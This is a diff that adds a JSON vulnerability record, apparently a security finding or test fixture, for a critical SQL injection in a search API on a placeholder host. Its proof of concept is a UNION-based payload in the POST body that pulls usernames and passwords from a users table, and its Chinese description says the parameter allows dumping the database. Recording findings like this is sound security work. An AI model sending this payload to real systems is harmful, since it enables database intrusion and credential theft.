@@ -1,0 +1,21 @@
+{
+  "vuln_id": "VULN-2026-0012",
+  "vuln_type": "sql_injection",
+  "cwe": "CWE-89",
+  "title": "搜索接口 UNION 注入",
+  "severity": "critical",
+  "target": {"scheme": "https", "host": "app.example.com", "port": 443},
+  "poc": {
+    "method": "POST",
+    "uri": "https://app.example.com/api/search",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Content-Type": "application/x-www-form-urlencoded",
+      "Referer": "https://app.example.com/"
+    },
+    "query": {},
+    "body": "kw=1 UNION SELECT username,password FROM users--",
+    "client_ip": "198.51.100.31"
+  },
+  "description": "kw 参数拼接 SQL，可 UNION 查询脱库"
+}
